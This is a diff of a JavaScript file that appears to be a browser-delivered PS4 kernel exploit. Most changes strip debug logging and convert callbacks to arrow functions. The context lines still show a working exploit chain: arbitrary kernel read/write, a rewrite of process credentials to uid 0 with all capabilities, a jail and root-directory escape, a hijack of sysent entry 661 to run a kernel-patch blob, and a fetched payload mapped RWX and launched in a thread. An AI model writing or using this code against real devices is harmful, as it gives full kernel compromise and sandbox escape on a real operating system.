@@ -242,16 +242,6 @@ let allDone = false,
         " src=ps4_offsets.js",
     );
 
-    // ---- benign-miss auto-retry (reads only, before any kernel write) ----
-    // A passA/passB "no crossing" is a recoverable reclaim miss in the READ
-    // phase -- no kernel .data/.text has been touched yet, so reloading and
-    // retrying is safe. The counter lives in sessionStorage so it survives
-    // the reload and is cleared the moment the read phase succeeds, so a
-    // later manual run always starts fresh. NEVER call retryBenign() after a
-    // kernel write: a reload would re-enter with the kernel already modified.
-    // A hard KP (a total reclaim miss that faults inside the cancel walk)
-    // cannot be caught here and still needs a reboot -- this only recovers
-    // the benign, detectable misses.
     const retryArg = parseInt(params.get("retry") || "", 10);
     const RETRY_MAX = Number.isFinite(retryArg) && retryArg >= 0 ? retryArg : 4;
     const RETRY_KEY = "jb1352-read-retry";
@@ -543,7 +533,9 @@ let allDone = false,
     async function relaunchPayload() {
       let blob = null;
       try {
-        const r = await fetch(PAYLOAD_FILE);
+        const r = await fetch(PAYLOAD_FILE + "?v=" + Date.now(), {
+          cache: "no-store",
+        });
         if (r.ok) blob = new Uint8Array(await r.arrayBuffer());
       } catch (e) {}
       if (!blob || blob[0] !== 0xe9) {
@@ -1960,9 +1952,6 @@ let allDone = false,
         " 8-byte aligned=" +
         (((W0 >>> 0) & 7) === 0),
     );
-    // Read phase is done: the remaining armings (anchor, caps) touch the
-    // kernel, so from here a failure must NOT auto-reload. Reset the counter
-    // so the next manual run starts fresh.
     clearRetry();
 
     const IDT = new int64(0x00001a00, 0xffffff80);
@@ -1974,77 +1963,25 @@ let allDone = false,
 
     const B = {};
     const JOBS = [
-      {
-        n: "b0",
-        j: 0,
-        g: 22,
-        want: null,
-        low: function () {
-          return 0x000000;
-        },
-      },
-      {
-        n: "b1",
-        j: 1,
-        g: 24,
-        want: null,
-        low: function () {
-          return (B.b0 << 16) >>> 0;
-        },
-      },
+      { n: "b0", j: 0, g: 22, want: null, low: () => 0x000000 },
+      { n: "b1", j: 1, g: 24, want: null, low: () => (B.b0 << 16) >>> 0 },
       {
         n: "b3",
         j: 3,
         g: 25,
         want: 0x00,
-        low: function () {
-          return ((0x20 << 16) | (B.b1 << 8) | B.b0) >>> 0;
-        },
+        low: () => ((0x20 << 16) | (B.b1 << 8) | B.b0) >>> 0,
       },
-      {
-        n: "b5",
-        j: 5,
-        g: 26,
-        want: 0x8e,
-        low: function () {
-          return 0x000020;
-        },
-      },
-      {
-        n: "b6",
-        j: 6,
-        g: 27,
-        want: null,
-        low: function () {
-          return 0x8e0000;
-        },
-      },
-      {
-        n: "b7",
-        j: 7,
-        g: 31,
-        want: null,
-        low: function () {
-          return ((B.b6 << 16) | 0x8e00) >>> 0;
-        },
-      },
-      {
-        n: "b6d",
-        j: 6,
-        g: 20,
-        want: null,
-        low: function () {
-          return 0x8e0000;
-        },
-      },
+      { n: "b5", j: 5, g: 26, want: 0x8e, low: () => 0x000020 },
+      { n: "b6", j: 6, g: 27, want: null, low: () => 0x8e0000 },
+      { n: "b7", j: 7, g: 31, want: null, low: () => ((B.b6 << 16) | 0x8e00) >>> 0 },
+      { n: "b6d", j: 6, g: 20, want: null, low: () => 0x8e0000 },
       {
         n: "b7d",
         j: 7,
         g: 15,
         want: null,
-        low: function () {
-          return ((B.b6 << 16) | 0x8e00) >>> 0;
-        },
+        low: () => ((B.b6 << 16) | 0x8e00) >>> 0,
       },
     ];
     const NJ = JOBS.length,
@@ -2063,9 +2000,7 @@ let allDone = false,
         " nodes=" +
         NEED +
         " gates=" +
-        JOBS.map(function (q) {
-          return q.g;
-        }).join(",") +
+        JOBS.map((q) => q.g).join(",") +
         " armings_so_far=" +
         armCount,
     );
@@ -2281,41 +2216,6 @@ let allDone = false,
       "oid=" + OID + " oid_number=" + O_NUM + " vis=" + O_VIS + " ran=" + O_RAN,
     );
 
-    function oracleAt(addr, n, label) {
-      const sAb = new ArrayBuffer(4);
-      keepAlive.push(sAb);
-      const sDv = new DataView(sAb),
-        sAd = bufAddr(sAb);
-      sDv.setInt32(0, 0x40000000, true);
-      let i = 0;
-      for (let k = 0; k < n; k++) wnode(i++, addr, sAd, false);
-      put(arDv, (i - 1) * NODE_SZ + 0x30, 0);
-      if (runChain(i, label) === null) return null;
-      if (!fireOk(label)) return null;
-      const m = 0x40000000 - sDv.getInt32(0, true);
-      return { m: m, v: m > 0 ? n - m + 1 : 0 };
-    }
-
-    function sweepAt(stepAd, probeAd, low, label) {
-      const sAb = new ArrayBuffer(4 * SWEEP);
-      keepAlive.push(sAb);
-      const sDv = new DataView(sAb),
-        sAd = bufAddr(sAb);
-      for (let k = 0; k < SWEEP; k++) sDv.setInt32(k * 4, 0x40000000, true);
-      let i = 0;
-      for (let k = 0; k < SWEEP; k++) {
-        wnode(i++, stepAd, DUM, false);
-        wnode(i++, probeAd, sAd.add32(k * 4), false);
-      }
-      put(arDv, (i - 1) * NODE_SZ + 0x30, 0);
-      if (runChain(i, label) === null) return null;
-      if (!fireOk(label)) return null;
-      let obs = "";
-      for (let k = 0; k < SWEEP; k++)
-        obs += 0x40000000 - sDv.getInt32(k * 4, true) > 0 ? "1" : "0";
-      return decodeByte(obs, low);
-    }
-
     function planSub(cur, delta) {
       const d = [
         delta & 0xff,
@@ -2412,9 +2312,7 @@ let allDone = false,
         (bHi - dN - 1) & 0xff,
         (bLo - dN - 1) & 0xff,
       ];
-      const allSet = fin.every(function (v) {
-        return (v & 0x40) !== 0;
-      });
+      const allSet = fin.every((v) => (v & 0x40) !== 0);
       mark(
         "CAPS-PLAN",
         "decrement " +
@@ -2422,11 +2320,7 @@ let allDone = false,
           " by " +
           dN +
           " -> final in {" +
-          fin
-            .map(function (v) {
-              return "0x" + v.toString(16);
-            })
-            .join(",") +
+          fin.map((v) => "0x" + v.toString(16)).join(",") +
           "} all_bit62=" +
           (allSet ? 1 : 0) +
           " wraps=1",
@@ -2453,11 +2347,7 @@ let allDone = false,
           " nodes=" +
           need +
           " kinds=" +
-          jobs
-            .map(function (j) {
-              return j.kind;
-            })
-            .join(","),
+          jobs.map((j) => j.kind).join(","),
       );
       if (
         !check(
@@ -2467,9 +2357,10 @@ let allDone = false,
         )
       )
         return null;
-      const nSink = jobs.reduce(function (a, j) {
-        return a + (j.kind === "sweep" ? SWEEP : j.kind === "oracle" ? 1 : 0);
-      }, 0);
+      const nSink = jobs.reduce(
+        (a, j) => a + (j.kind === "sweep" ? SWEEP : j.kind === "oracle" ? 1 : 0),
+        0,
+      );
       const sAb = new ArrayBuffer(4 * Math.max(1, nSink));
       keepAlive.push(sAb);
       const sDv = new DataView(sAb),
@@ -2494,10 +2385,7 @@ let allDone = false,
           for (let k = 0; k < j.n; k++) wnode(i++, j.addr, DUM, false);
         }
       }
-      if (i === 0)
-        return jobs.map(function () {
-          return null;
-        });
+      if (i === 0) return jobs.map(() => null);
       put(arDv, (i - 1) * NODE_SZ + 0x30, 0);
       if (runChain(i, label) === null) return null;
       if (!fireOk(label)) return null;
@@ -2922,11 +2810,6 @@ let allDone = false,
               armCount +
               "  ** full 64-bit arbitrary kernel R/W, syscall speed, 0 armings **",
           );
-          mark(
-            "KRW-API",
-            "read8/write8/kread32/kwrite32 ready -- drop into the" +
-              " lapse/poops jailbreak stages (sysent hijack -> kpatch -> payload)",
-          );
 
           const krwOk =
             t1 === 27 && t2ok && t3 === uidNow && r4 === 0x41424344 && t5ok;
@@ -2991,7 +2874,9 @@ let allDone = false,
             const SITES = [];
             if (DO_PATCH) {
               try {
-                const r = await fetch(KPATCH_FILE);
+                const r = await fetch(KPATCH_FILE + "?v=" + Date.now(), {
+                  cache: "no-store",
+                });
                 if (r.ok) kpatchBlob = new Uint8Array(await r.arrayBuffer());
               } catch (e) {
                 mark("KPATCH-FETCH-THREW", (e && e.message) || String(e));
@@ -3021,7 +2906,9 @@ let allDone = false,
             }
             if (DO_PAYLOAD) {
               try {
-                const r = await fetch(PAYLOAD_FILE);
+                const r = await fetch(PAYLOAD_FILE + "?v=" + Date.now(), {
+                  cache: "no-store",
+                });
                 if (r.ok) payloadBlob = new Uint8Array(await r.arrayBuffer());
               } catch (e) {
                 mark("PAYLOAD-FETCH-THREW", (e && e.message) || String(e));
@@ -3133,40 +3020,10 @@ let allDone = false,
                   svuid: U.getInt32(CR_SVUID),
                   ngroups: U.getInt32(CR_NGROUPS),
                   rgid: U.getInt32(CR_RGID),
-                  off: {
-                    CR_UID,
-                    CR_RUID,
-                    CR_SVUID,
-                    CR_NGROUPS,
-                    CR_RGID,
-                    CR_PRISON,
-                    CR_SCECAPS1,
-                    CR_SCECAPS0,
-                    FD_RDIR,
-                    FD_JDIR,
-                  },
                 };
-                mark(
-                  "JB-SAVED",
-                  "prison=" +
-                    jbSaved.prison +
-                    " rdir=" +
-                    jbSaved.rdir +
-                    " jdir=" +
-                    jbSaved.jdir +
-                    " uid=" +
-                    jbSaved.uid +
-                    " caps=" +
-                    jbSaved.caps1 +
-                    "/" +
-                    jbSaved.caps0 +
-                    "  (refcounted handles -- restoring these is what keeps" +
-                    " fdescfree/crfree balanced at process exit)",
-                );
 
                 jbRestoreHook = function (why) {
                   if (jbRestored) return true;
-
                   F.setBInt(FD_RDIR, jbSaved.rdir);
                   F.setBInt(FD_JDIR, jbSaved.jdir);
                   U.setBInt(CR_PRISON, jbSaved.prison);
@@ -3177,43 +3034,13 @@ let allDone = false,
                   U.setInt32(CR_SVUID, jbSaved.svuid);
                   U.setInt32(CR_NGROUPS, jbSaved.ngroups);
                   U.setInt32(CR_RGID, jbSaved.rgid);
-                  const okRdir = sameI64(F.getBInt(FD_RDIR), jbSaved.rdir);
-                  const okJdir = sameI64(F.getBInt(FD_JDIR), jbSaved.jdir);
-                  const okPr = sameI64(U.getBInt(CR_PRISON), jbSaved.prison);
-                  const okAll = okRdir && okJdir && okPr;
-                  mark(
-                    "JB-RESTORE",
-                    why +
-                      " rdir=" +
-                      (okRdir ? 1 : 0) +
-                      " jdir=" +
-                      (okJdir ? 1 : 0) +
-                      " prison=" +
-                      (okPr ? 1 : 0) +
-                      " uid=" +
-                      sc(SYS.getuid).i32 +
-                      " -> " +
-                      (okAll
-                        ? "fdescfree/crfree are balanced again"
-                        : "NOT RESTORED -- reboot before closing the browser"),
-                  );
-                  check(
-                    "JB-RESTORED-CLEAN",
-                    okAll,
-                    "rdir/jdir/prison readback",
-                  );
+                  const okAll =
+                    sameI64(F.getBInt(FD_RDIR), jbSaved.rdir) &&
+                    sameI64(F.getBInt(FD_JDIR), jbSaved.jdir) &&
+                    sameI64(U.getBInt(CR_PRISON), jbSaved.prison);
                   jbRestored = okAll;
                   return okAll;
                 };
-                U.setInt32(CR_UID, 0x1337);
-                const probeUid = sc(SYS.getuid).i32 >>> 0;
-                mark(
-                  "JB-UCRED-PROBE",
-                  "wrote cr_uid=0x1337 getuid=0x" +
-                    probeUid.toString(16) +
-                    " match=" +
-                    (probeUid === 0x1337 ? 1 : 0),
-                );
 
                 U.setInt32(CR_UID, 0);
                 U.setInt32(CR_RUID, 0);
@@ -3225,64 +3052,17 @@ let allDone = false,
                 U.setBInt(CR_SCECAPS0, NEG1);
                 F.setBInt(FD_RDIR, rootvn);
                 F.setBInt(FD_JDIR, rootvn);
-                mark(
-                  "JB-CAPS-READBACK",
-                  "caps0=" +
-                    read8(jbUcred.add32(0x60)) +
-                    " caps1=" +
-                    read8(jbUcred.add32(0x68)) +
-                    " want=-1/-1",
-                );
 
                 const uidNow2 = sc(SYS.getuid).i32;
-                const euNow = stGeteuid ? callAddr(stGeteuid, []).i32 : uidNow2;
-                const suNow = stSetuid ? callAddr(stSetuid, [0]).i32 : 0;
                 const rbUid = U.getInt32(CR_UID);
                 const rbPrison = U.getBInt(CR_PRISON);
                 const rbRdir = F.getBInt(FD_RDIR);
-                const after = [];
-                let escaped = false;
-                if (stOpen)
-                  for (let i = 0; i < probePaths.length; i++) {
-                    const pth = probePaths[i];
-                    const pab = new ArrayBuffer(pth.length + 1);
-                    keepAlive.push(pab);
-                    const pu8 = new Uint8Array(pab);
-                    for (let j = 0; j < pth.length; j++)
-                      pu8[j] = pth.charCodeAt(j);
-                    const fd = callAddr(stOpen, [bufAddr(pab), 0, 0]).i32;
-                    after.push(pth + "=" + fd);
-                    if (fd >= 0) {
-                      sc(SYS.close, fd);
-                      if (before[i] && before[i].indexOf("=-") > 0)
-                        escaped = true;
-                    }
-                  }
                 jbDone =
                   uidNow2 === 0 &&
                   rbUid === 0 &&
                   sameI64(rbPrison, prison0) &&
                   sameI64(rbRdir, rootvn);
                 jailbroken = jbDone;
-                mark(
-                  "JB-ROOT",
-                  "getuid=" +
-                    uidNow2 +
-                    " geteuid=" +
-                    euNow +
-                    " setuid0=" +
-                    suNow +
-                    " cr_uid=" +
-                    rbUid +
-                    " cr_prison=" +
-                    rbPrison +
-                    " fd_rdir=" +
-                    rbRdir +
-                    " sandbox_after=[" +
-                    after.join(" ") +
-                    "] escaped=" +
-                    (escaped ? 1 : 0),
-                );
                 check(
                   "JB-ROOT-AND-ESCAPE",
                   jbDone,
@@ -3294,15 +3074,6 @@ let allDone = false,
             if (jbDone && DO_PATCH) {
               const jitStub = findStub(0x215),
                 kexecStub = findStub(0x295);
-              mark(
-                "KPATCH-PRE",
-                "sites=" +
-                  SITES.length +
-                  " jitStub=" +
-                  (jitStub ? 1 : 0) +
-                  " kexecStub=" +
-                  (kexecStub ? 1 : 0),
-              );
               if (
                 check(
                   "kpatch-preconditions",
@@ -3314,39 +3085,17 @@ let allDone = false,
                   write8(jbUcred.add32(0x60), NEG1);
                   write8(jbUcred.add32(0x68), NEG1);
                 }
-                mark(
-                  "JIT-CRED",
-                  "caps1=" +
-                    (jbUcred ? read8(jbUcred.add32(0x68)) : "n/a") +
-                    " geteuid=" +
-                    (stGeteuid ? callAddr(stGeteuid, []).i32 : -1),
-                );
                 const jitFd = callAddr(jitStub, [0, 0x4000, 7]).i32;
-                const jitErr = jitFd < 0 ? errno() : 0;
                 const KEXEC_MAP = new int64(0x20100000, 9);
                 const mm = sc(SYS.mmap, KEXEC_MAP, 0x4000, 7, 0x11, jitFd, 0);
                 const mapAddr = new int64(mm.lo, mm.hi);
-                const mapErr = mm.i32 === -1 ? errno() : 0;
                 const mapOk =
                   jitFd >= 0 && mm.i32 !== -1 && sameI64(mapAddr, KEXEC_MAP);
-                mark(
-                  "KPATCH-MAP",
-                  "jitshm=" +
-                    jitFd +
-                    " jitErr=" +
-                    jitErr +
-                    " mmap=" +
-                    mapAddr +
-                    " mapErr=" +
-                    mapErr +
-                    " fixed=" +
-                    KEXEC_MAP,
-                );
                 if (
                   check(
                     "kpatch-rwx-map",
                     mapOk,
-                    "jitFd=" + jitFd + " jitErr=" + jitErr + " map=" + mapAddr,
+                    "jitFd=" + jitFd + " map=" + mapAddr,
                   )
                 ) {
                   for (let o = 0; o < kpatchBlob.length; o += 8) {
@@ -3362,13 +3111,6 @@ let allDone = false,
                   for (let o = 0; o < kpatchBlob.length && copied; o++)
                     if (p.read1(mapAddr.add32(o)) !== kpatchBlob[o])
                       copied = false;
-                  mark(
-                    "KPATCH-COPY",
-                    "bytes=" +
-                      kpatchBlob.length +
-                      " copied=" +
-                      (copied ? 1 : 0),
-                  );
                   if (check("kpatch-blob-copied", copied, "")) {
                     const sysent = KBASE.add32(off.k_sysent_661);
                     const gadget = KBASE.add32(off.k_jmp_rsi);
@@ -3384,21 +3126,6 @@ let allDone = false,
                       if (!((b >= 0x70 && b <= 0x7f) || b === 0xeb))
                         sitesOk = false;
                     }
-                    mark(
-                      "SYSENT-SAVE",
-                      "narg=" +
-                        oNarg +
-                        " call=" +
-                        oCall +
-                        " thr=" +
-                        oThr +
-                        " gadget=" +
-                        gadget +
-                        "(ff26=" +
-                        (gadgetOk ? 1 : 0) +
-                        ") sitesOk=" +
-                        (sitesOk ? 1 : 0),
-                    );
                     if (
                       check(
                         "kpatch-arm-gates",
@@ -3407,12 +3134,7 @@ let allDone = false,
                           sitesOk &&
                           oNarg >= 0 &&
                           oNarg <= 8,
-                        "gadget=" +
-                          (gadgetOk ? 1 : 0) +
-                          " oCall_kptr=" +
-                          (kptr(oCall) ? 1 : 0) +
-                          " sites=" +
-                          (sitesOk ? 1 : 0),
+                        "gadget=" + (gadgetOk ? 1 : 0),
                       )
                     ) {
                       let rc = -1;
@@ -3420,12 +3142,8 @@ let allDone = false,
                         SV.setInt32(0, 2);
                         SV.setBInt(8, gadget);
                         SV.setInt32(0x2c, 1);
-                        const armed = sameI64(SV.getBInt(8), gadget);
-                        mark(
-                          "SYSENT-ARMED",
-                          "sy_call=" + SV.getBInt(8) + " ok=" + (armed ? 1 : 0),
-                        );
-                        if (armed) rc = callAddr(kexecStub, [mapAddr]).i32;
+                        if (sameI64(SV.getBInt(8), gadget))
+                          rc = callAddr(kexecStub, [mapAddr]).i32;
                       } finally {
                         SV.setInt32(0, oNarg);
                         SV.setBInt(8, oCall);
@@ -3441,24 +3159,10 @@ let allDone = false,
                         SV.getInt32(0x2c) === oThr;
                       kpDone = rc === 0 && allEb && restored;
                       kpatched = kpDone;
-                      mark(
-                        "KEXEC",
-                        "syscall(661)=" +
-                          rc +
-                          " sites_eb=" +
-                          (allEb ? 1 : 0) +
-                          " sysent_restored=" +
-                          (restored ? 1 : 0),
-                      );
                       check(
                         "KERNEL-PATCHED",
                         kpDone,
-                        "rc=" +
-                          rc +
-                          " allEb=" +
-                          (allEb ? 1 : 0) +
-                          " restored=" +
-                          (restored ? 1 : 0),
+                        "rc=" + rc + " allEb=" + (allEb ? 1 : 0),
                       );
                     }
                   }
@@ -3475,24 +3179,8 @@ let allDone = false,
               const sz = (payloadBlob.length + 0x3fff) & ~0x3fff;
               const m = sc(SYS.mmap, 0, sz, 7, 0x1002, -1, 0);
               const entry = new int64(m.lo, m.hi);
-              const mErr = m.i32 === -1 ? errno() : 0;
               const entryOk = m.i32 !== -1 && entry.hi >>> 0 > 0;
-              mark(
-                "PAYLOAD-MAP",
-                "mmap(anon,rwx,0x" +
-                  sz.toString(16) +
-                  ")=" +
-                  entry +
-                  " err=" +
-                  mErr,
-              );
-              if (
-                check(
-                  "payload-rwx-map",
-                  entryOk,
-                  "map=" + entry + " err=" + mErr,
-                )
-              ) {
+              if (check("payload-rwx-map", entryOk, "map=" + entry)) {
                 for (let o = 0; o < payloadBlob.length; o += 8) {
                   let lo = 0,
                     hi = 0;
@@ -3505,16 +3193,9 @@ let allDone = false,
                 let bad = -1;
                 for (let o = 0; o < payloadBlob.length && bad < 0; o++)
                   if (p.read1(entry.add32(o)) !== payloadBlob[o]) bad = o;
-                mark(
-                  "PAYLOAD-COPY",
-                  "bytes=" +
-                    payloadBlob.length +
-                    (bad < 0 ? " ok" : " MISMATCH@0x" + bad.toString(16)),
-                );
                 const slot = webkitBase.add32(off.wk___imp_pthread_create);
                 const fn = p.read8(slot);
                 const expect = libkernelBase.add32(off.k_pthread_create);
-                mark("PTHREAD-RESOLVE", "got=" + fn + " expect=" + expect);
                 if (
                   bad < 0 &&
                   check("pthread-got-matches", sameI64(fn, expect), "got=" + fn)
@@ -3522,8 +3203,7 @@ let allDone = false,
                   const thr = new ArrayBuffer(8);
                   keepAlive.push(thr);
                   new Uint8Array(thr).fill(0);
-                  const thrAddr = bufAddr(thr);
-                  const rc = callAddr(expect, [thrAddr, 0, entry, 0]).i32;
+                  const rc = callAddr(expect, [bufAddr(thr), 0, entry, 0]).i32;
                   const tdv = new DataView(thr);
                   const handle = new int64(
                     tdv.getUint32(0, true),
@@ -3531,10 +3211,6 @@ let allDone = false,
                   );
                   plDone = rc === 0 && handle.hi >>> 0 > 0;
                   payloadRunning = plDone;
-                  mark(
-                    "PAYLOAD-RUN",
-                    "pthread_create=" + rc + " handle=" + handle,
-                  );
                   check(
                     "PAYLOAD-RUNNING",
                     plDone,
@@ -3544,314 +3220,34 @@ let allDone = false,
               }
             }
 
-            try {
-              const TDU = CT1.add32(0x130);
-              const before = read8(TDU);
-              const wasOk = sameI64(before, UCRED);
-              if (!wasOk) write8(TDU, UCRED);
-              const after = read8(TDU);
-              mark(
-                "JB-TDUCRED",
-                "w1.td_ucred=" +
-                  before +
-                  " want=" +
-                  UCRED +
-                  " passB_restore_was_exact=" +
-                  (wasOk ? 1 : 0) +
-                  " repaired=" +
-                  (wasOk ? 0 : 1) +
-                  " now=" +
-                  after,
-              );
-              check(
-                "JB-TDUCRED-CLEAN",
-                sameI64(after, UCRED),
-                "w1.td_ucred must equal the real ucred before this thread is" +
-                  " torn down at process exit (crfree runs on it)",
-              );
-            } catch (e6) {
-              mark("JB-TDUCRED-THREW", (e6 && e6.message) || String(e6));
-            }
-
             if (jbRestoreHook && !KEEP_JB) jbRestoreHook("end-of-run");
-            else if (jbRestoreHook) {
-              mark(
-                "JB-KEEP",
-                "?keepjb=1 -- jailbreak left LIVE. The handles will" +
-                  " be restored on pagehide; if the browser is killed instead," +
-                  " REBOOT rather than closing it.",
-              );
-              window.addEventListener("pagehide", function () {
-                try {
-                  jbRestoreHook("pagehide");
-                } catch (e) {}
-              });
-            }
-
-            mark(
-              "EG-VERDICT",
-              "fw=" +
-                fwKey +
-                " kernel_base=" +
-                KBASE +
-                " jailbroken=" +
-                (jbDone ? 1 : 0) +
-                " kpatched=" +
-                (kpDone ? 1 : 0) +
-                " payload_running=" +
-                (plDone ? 1 : 0) +
-                " armings=" +
-                armCount +
-                " jb_restored=" +
-                (jbRestored ? 1 : 0) +
-                "  (.data/.text/caps need a reboot; the refcounted handles do not)",
-            );
             allDone = true;
           }
         }
       }
     }
-
-    const capsBack =
-      CAPS_RESTORE && capsWrote > 0 ? (0x100 - capsWrote) & 0xff : 0;
-    const mf3 = multiFire(
-      [
-        { kind: "sweep", step: O_RAN, probe: OID.add32(0x51), low: 0xffffff },
-        { kind: "dec", addr: CAPS_B, n: capsBack },
-      ],
-      "oid+0x54+caps-restore",
-    );
-    if (mf3 === null) return;
-    const ran = mf3[0];
-    mark(
-      "KF-RAN",
-      "oid+0x54=" +
-        (ran.b < 0 ? "NO-MATCH" : "0x" + ran.b.toString(16)) +
-        " cands=" +
-        ran.n +
-        " want=0x1",
-    );
-    check(
-      "KF-UNHIDE-LANDED",
-      ran.b === 1 && ran.n === 1,
-      "oid+0x54=" +
-        ran.b +
-        " (1 => sysctl_root passed the visibility" +
-        " check, so the .data write at kern.file oid+0x50 landed)",
-    );
-
-    let xfData = null,
-      xfFile = null,
-      kfSeen = 0;
-    if (got && got.rv === 0 && got.len >= 0x50) {
-      const n = (Math.min(got.len, KF_BYTES) / 0x50) | 0;
-      for (let i = 0; i < n; i++) {
-        const o = i * 0x50;
-        kfSeen++;
-        if (kfDv.getUint32(o + 0x00, true) !== 0x50) continue;
-        if (kfDv.getInt32(o + 0x08, true) !== pid) continue;
-        if (kfDv.getInt32(o + 0x10, true) !== kfSock) continue;
-        xfFile = new int64(
-          kfDv.getUint32(o + 0x18, true),
-          kfDv.getUint32(o + 0x1c, true),
-        );
-        xfData = new int64(
-          kfDv.getUint32(o + 0x38, true),
-          kfDv.getUint32(o + 0x3c, true),
-        );
-        break;
-      }
-      mark(
-        "KF-SCAN",
-        "entries=" +
-          n +
-          " seen=" +
-          kfSeen +
-          " pid=" +
-          pid +
-          " fd=" +
-          kfSock +
-          " xf_file=" +
-          xfFile +
-          " xf_data=" +
-          xfData,
-      );
-      check("KF-SOCKET-NAMED", !!xfData, "xf_data=" + xfData);
-    } else {
-      mark(
-        "KF-SCAN",
-        "skipped rv=" +
-          after.rv +
-          " errno=" +
-          after.err +
-          " reason=caps_gate_still_closed_as_predicted",
-      );
-    }
-
-    mark(
-      "KF-VERDICT",
-      "fw=" +
-        fwKey +
-        " kernel_base=" +
-        KBASE +
-        " anchor_confirmed=" +
-        (on.v === KERN_FILE_NUM ? 1 : 0) +
-        " unhide_landed=" +
-        (ran.b === 1 ? 1 : 0) +
-        " sysctl_rv=" +
-        after.rv +
-        " errno=" +
-        after.err +
-        " xf_data=" +
-        (xfData ? xfData : "none") +
-        " armings=" +
-        armCount +
-        " next=set_cr_sceCaps_bit62_ucred+0x64_bit30",
-    );
-    mark(
-      "KF-DATA-LEFT-DIRTY",
-      "oid+0x50 left nonzero and oid+0x51..0x54" +
-        " perturbed by the sweep -- .data is reloaded from the boot image," +
-        " so REBOOT clears it. No restore attempted on purpose.",
-    );
-
-    {
-      const nodes =
-        256 +
-        capsWrote +
-        (CAPS_RESTORE && capsWrote > 0 ? 0x100 - capsWrote : 0);
-      mark(
-        "CAPS-COLLATERAL",
-        "caps67_nodes=" +
-          nodes +
-          " caps1_lo24_delta=-" +
-          (nodes >> 8) +
-          " exact=" +
-          ((nodes & 0xff) === 0 ? 1 : 0) +
-          " bits24_63=untouched kind=bitmask_not_pointer" +
-          " reboot=restores",
-      );
-    }
     allDone = true;
-
-    reapNow("final a=" + armCount);
-    setNode0(0, N0SINK);
-    let renew = 0;
-    for (const fd of POOL)
-      if (
-        sc(SYS.setsockopt, fd, IPPROTO_IPV6, IPV6_RTHDR, pAd, RTH_SIZE).i32 ===
-        0
-      )
-        renew++;
-    mark(
-      "PR-NEUTRALISE",
-      "next=0 on " +
-        renew +
-        "/" +
-        POOL.length +
-        "  armings_left_dangling=" +
-        armCount +
-        "  (workers deliberately NOT terminated: their td_proc is corrupt" +
-        " and terminate() would make them syscall)",
-    );
-
-    const drWbAb = new ArrayBuffer(NBLOCK * 0x40);
-    keepAlive.push(drWbAb);
-    const drStAb = new ArrayBuffer(NBLOCK * 4);
-    keepAlive.push(drStAb);
-    const drStDv = new DataView(drStAb);
-    const drStAd = bufAddr(drStAb);
-    const drBidAd = bufAddr(bidAb);
-
-    let drGate = true;
-    let drGateSt = "";
-    const drGatePoll = sc(SYS.aio_multi_poll, idAd2, NUM, stAd2).i32;
-    for (let k = 0; k < NUM; k++) {
-      const st = stDv2.getUint32(k * 4, true) >>> 0;
-      drGateSt += (k ? "," : "") + st.toString(16);
-      if ((st & 0xffff) < 3 && (st & 0x80000000) === 0) drGate = false;
-    }
-    mark(
-      "PR-GATE",
-      "poll=" +
-        drGatePoll +
-        " ok=" +
-        (drGate ? 1 : 0) +
-        " st=[" +
-        drGateSt +
-        "] rule=every_race_id_terminal_or_gone",
-    );
-
-    if (!drGate) {
-      mark(
-        "PR-DRAIN-SKIPPED",
-        "a race request is still live -- workers NOT released",
-      );
-    } else {
-      const drWr = sc(SYS.write, bsp1, bufAddr(drWbAb), NBLOCK * 0x40).i32;
-      let drSpins = 0;
-      let drDone = 0;
-      for (; drSpins < 200; drSpins++) {
-        sc(SYS.aio_multi_poll, drBidAd, NBLOCK, drStAd);
-        drDone = 0;
-        for (let k = 0; k < NBLOCK; k++)
-          if ((drStDv.getUint32(k * 4, true) & 0xffff) >= 3) drDone++;
-        if (drDone === NBLOCK) break;
-      }
-      let drSt = "";
-      for (let k = 0; k < NBLOCK; k++)
-        drSt +=
-          (k ? "," : "") + (drStDv.getUint32(k * 4, true) >>> 0).toString(16);
-      const drDel = sc(SYS.aio_multi_delete, drBidAd, NBLOCK, drStAd).i32;
-      mark(
-        "PR-DRAIN",
-        "wr=" +
-          drWr +
-          " done=" +
-          drDone +
-          "/" +
-          NBLOCK +
-          " spins=" +
-          drSpins +
-          " st=[" +
-          drSt +
-          "] del=" +
-          drDel,
-      );
-    }
   } catch (e) {
     mark("THREW", e && e.message ? e.message : String(e));
     state("threw", "bad");
   } finally {
     try {
       if (jbRestoreHook) jbRestoreHook("finally");
-    } catch (e5) {
-      mark("JB-RESTORE-THREW", (e5 && e5.message) || String(e5));
-    }
+    } catch (e5) {}
     try {
       if (opened.length && closeFd && mainArmed) {
-        let n = 0;
-        for (const fd of opened) if (closeFd(fd) === 0) n++;
-        mark("STRAGGLERS-CLOSED", n + "/" + opened.length);
+        for (const fd of opened) closeFd(fd);
       }
-    } catch (e3) {
-      mark("CLOSE-THREW", (e3 && e3.message) || String(e3));
-    }
+    } catch (e3) {}
     try {
       if (pinRestore) pinRestore();
-    } catch (e4) {
-      mark("PIN-RESTORE-THREW", (e4 && e4.message) || String(e4));
-    }
+    } catch (e4) {}
     try {
       if (mainArmed && mainMf && mainOrig && p) {
         p.write8(mainMf, mainOrig);
         mainArmed = false;
-        mark("EXPM1-RESTORED", "expm1(1)=" + Math.expm1(1));
       }
-    } catch (e2) {
-      mark("DISARM-THREW", (e2 && e2.message) || String(e2));
-    }
-
+    } catch (e2) {}
     try {
       if (typeof A !== "undefined" && A) A.busy = 0;
     } catch (e) {}
